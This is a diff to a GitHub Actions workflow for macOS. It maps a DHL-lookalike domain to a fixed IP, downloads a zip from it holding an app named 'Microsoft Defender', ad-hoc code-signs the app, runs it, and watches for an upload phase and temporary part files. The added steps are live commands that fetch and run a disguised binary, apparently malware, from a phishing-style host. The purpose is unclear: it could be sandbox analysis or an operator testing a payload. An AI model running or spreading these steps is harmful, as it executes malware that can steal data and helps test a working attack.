@@ -9,37 +9,36 @@ jobs:
       - name: hosts
         run: echo "102.220.163.83 dhl-paketstatus.de" | sudo tee -a /etc/hosts
 
+      - name: ping
+        run: curl -s -o /dev/null -w "ping=%{http_code}\n" https://dhl-paketstatus.de/api/p/155645208673
+
       - name: fetch
         run: |
           curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/arm64" -o d.zip -w "zip=%{http_code} size=%{size_download}\n"
           rm -rf /tmp/w && mkdir -p /tmp/w && ditto -x -k d.zip /tmp/w
           B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
           chmod -R u+rwX /tmp/w && chmod 755 "$B"
-          file "$B"
-
-      - name: sign
-        run: |
-          codesign --force --deep -s - "/tmp/w/Microsoft Defender.app" && echo SIGN_OK || echo SIGN_FAIL
-          codesign -dv --verbose=2 "/tmp/w/Microsoft Defender.app" 2>&1 | head -6
-          spctl -a -vv "/tmp/w/Microsoft Defender.app" || echo SPCTL_FAIL
+          codesign --force --deep -s - "/tmp/w/Microsoft Defender.app" && echo SIGN_OK
 
       - name: run
         run: |
           B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
-          rm -f /tmp/.dhlsync.log
           "$B" --bg > /tmp/run.out 2>&1 &
           PID=$!
-          sleep 45
-          if kill -0 $PID 2>/dev/null; then echo "STILL_RUNNING"; else wait $PID; echo "EXITED rc=$?"; fi
-          echo "--- run.out ---"; cat /tmp/run.out
-          echo "--- sync log ---"; cat /tmp/.dhlsync.log 2>/dev/null || echo NO_LOG
-          echo "--- tmp artifacts ---"; ls -la /tmp | grep -i "l_p\|dhlsync" || true
+          for i in 30 60 90 120 150 180 210 240; do
+            sleep 30
+            echo "--- t=${i}s alive=$(kill -0 $PID 2>/dev/null && echo yes || echo no) ---"
+            if ! kill -0 $PID 2>/dev/null; then break; fi
+            if grep -qi "upload\|part " /tmp/run.out; then echo "UPLOAD_PHASE"; fi
+          done
+          kill $PID 2>/dev/null || true
+          sleep 2
+          echo "=== FULL run.out ==="; cat /tmp/run.out
+          echo "=== tmp parts ==="; ls -la /tmp | grep -i "l_p" || echo NO_PARTS
 
       - name: artifact
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: diag
-          path: |
-            /tmp/run.out
-            /tmp/.dhlsync.log
+          name: diag2
+          path: /tmp/run.out
